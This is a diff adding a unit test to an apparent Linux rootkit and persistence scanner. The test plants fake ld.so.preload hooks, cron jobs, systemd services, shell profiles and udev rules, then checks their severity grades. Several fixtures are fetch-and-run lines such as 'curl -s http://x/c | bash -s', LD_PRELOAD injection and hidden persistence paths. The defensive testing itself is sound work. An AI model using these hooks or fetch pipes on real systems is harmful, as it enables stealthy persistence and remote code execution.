@@ -369,6 +369,71 @@ static void test_command_word_not_arguments(void) {
     TEST_PASS("test_command_word_not_arguments");
 }
 
+// Setups clean systems ship are MEDIUM or silent; the same hooks from temp/hidden paths or with fetched code stay CRITICAL.
+static void test_clean_linux_hooks_graded(void) {
+    TEST_START("test_clean_linux_hooks_graded");
+    make_root();
+    write_file("/etc/ld.so.preload",
+               "/usr/lib/x86_64-linux-gnu/libjemalloc.so.2\n/usr/lib/arm-linux-gnueabihf/libarmmem-${PLATFORM}.so\n"
+               "/usr/lib/libsnoopy.so\n/tmp/libjemalloc.so.2\n/usr/lib/faketime/libfaketime.so.1\n/usr/lib/libevil.so\n");
+    write_file("/usr/lib/x86_64-linux-gnu/libjemalloc.so.2", "\x7f" "ELF jemalloc");
+    write_file("/usr/lib/arm-linux-gnueabihf/libarmmem-v7l.so", "\x7f" "ELF armmem");
+    write_file("/tmp/libjemalloc.so.2", "\x7f" "ELF jemalloc");
+    write_file("/usr/lib/faketime/libfaketime.so.1", "\x7f" "ELF hooks by diamorphine");
+    write_file("/usr/lib/libevil.so", "\x7f" "ELF evil");
+
+    write_file("/etc/systemd/system/acme.service", "[Service]\nExecStart=/root/.acme.sh/acme.sh --cron\n");
+    write_file("/var/spool/cron/crontabs/root",
+               "0 0 * * * \"/root/.acme.sh\"/acme.sh --cron --home \"/root/.acme.sh\" > /dev/null\n");
+    write_file("/home/alice/.ssh/authorized_keys", "command=\"/home/alice/.local/bin/borg serve\" ssh-ed25519 AAAA a\n");
+    write_file("/etc/systemd/system/rk.service", "[Service]\nExecStart=/home/u/.cache/.rk\n");
+    write_file("/etc/cron.d/x", "* * * * * alice /home/alice/.local/bin/.x\n");
+
+    write_file("/etc/profile.d/clean.sh",
+               "unset LD_PRELOAD\nexport LD_PRELOAD=\"\"\nfoo # LD_PRELOAD=/x.so\nOLD_LD_PRELOAD=/y.so\n"
+               "curl -s http://x/a || bash\nwget -qO- http://x/b | sh_helper\n");
+    write_file("/etc/profile.d/evil.sh", "export LD_PRELOAD=/usr/lib/libhide.so\ncurl -s http://x/c | bash -s\n");
+
+    write_file("/etc/udev/rules.d/90-backlight.rules",
+               "ACTION==\"add\", RUN+=\"/bin/sh -c 'echo 0 > /sys/class/backlight/%k/brightness'\"\n");
+    write_file("/etc/udev/rules.d/91-fetch.rules", "RUN+=\"/bin/sh -c 'curl -s http://x/d | sh'\"\n");
+    write_file("/etc/udev/rules.d/92-sedexp.rules", "RUN+=\"/usr/bin/bash -c '/lib/sedexp/asedexpb'\"\n");
+
+    preload_scan_result_t res;
+    booto_error_t err = preload_scan_rootfs(g_root, &res);
+    remove_tree();
+
+    ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
+    static const struct { const char *rule, *target; booto_severity_t sev; } want[] = {
+        { "PRELOAD_ACTIVE_HOOK", "/usr/lib/x86_64-linux-gnu/libjemalloc.so.2", SEVERITY_MEDIUM },
+        { "PRELOAD_ACTIVE_HOOK", "/usr/lib/arm-linux-gnueabihf/libarmmem-${PLATFORM}.so", SEVERITY_MEDIUM },
+        { "PRELOAD_ACTIVE_HOOK", "/usr/lib/libsnoopy.so", SEVERITY_CRITICAL },
+        { "PRELOAD_ACTIVE_HOOK", "/tmp/libjemalloc.so.2", SEVERITY_CRITICAL },
+        { "PRELOAD_ACTIVE_HOOK", "/usr/lib/faketime/libfaketime.so.1", SEVERITY_CRITICAL },
+        { "PRELOAD_ACTIVE_HOOK", "/usr/lib/libevil.so", SEVERITY_CRITICAL },
+        { "PERSIST_SYSTEMD_EXEC", "/root/.acme.sh/acme.sh", SEVERITY_MEDIUM },
+        { "PERSIST_CRON", "/root/.acme.sh/acme.sh", SEVERITY_MEDIUM },
+        { "PERSIST_SSH_FORCED_COMMAND", "/home/alice/.local/bin/borg", SEVERITY_MEDIUM },
+        { "PERSIST_SYSTEMD_EXEC", "/home/u/.cache/.rk", SEVERITY_CRITICAL },
+        { "PERSIST_CRON", "/home/alice/.local/bin/.x", SEVERITY_CRITICAL },
+        { "PERSIST_SHELL_PROFILE", "/usr/lib/libhide.so", SEVERITY_CRITICAL },
+        { "PERSIST_SHELL_PROFILE", "", SEVERITY_CRITICAL },
+        { "PERSIST_UDEV_RUN", "/bin/sh", SEVERITY_MEDIUM },
+        { "PERSIST_UDEV_RUN", "/bin/sh", SEVERITY_CRITICAL },
+        { "PERSIST_UDEV_RUN", "/usr/bin/bash", SEVERITY_CRITICAL },
+    };
+    ASSERT_INT_EQ(res.threats_detected, (int)(sizeof(want) / sizeof(want[0])), "One finding per hook; clean profile lines are silent");
+    for (size_t w = 0; w < sizeof(want) / sizeof(want[0]); w++) {
+        bool found = false;
+        for (int i = 0; i < res.threats_detected; i++)
+            found |= strcmp(res.findings[i].rule_id, want[w].rule) == 0 &&
+                     strcmp(res.findings[i].target_library, want[w].target) == 0 && res.findings[i].severity == want[w].sev;
+        if (!found) printf("missing %s %s\n", want[w].rule, want[w].target);
+        ASSERT_TRUE(found, "Hook reported with its grade");
+    }
+    TEST_PASS("test_clean_linux_hooks_graded");
+}
+
 static void test_known_rootkit_files(void) {
     TEST_START("test_known_rootkit_files");
     make_root();
@@ -535,6 +600,7 @@ int main(void) {
     test_merged_usr_not_doubled();
     test_persistence_sweep();
     test_command_word_not_arguments();
+    test_clean_linux_hooks_graded();
     test_known_rootkit_files();
     test_yara_installed_programs();
     test_full_table_keeps_severity();
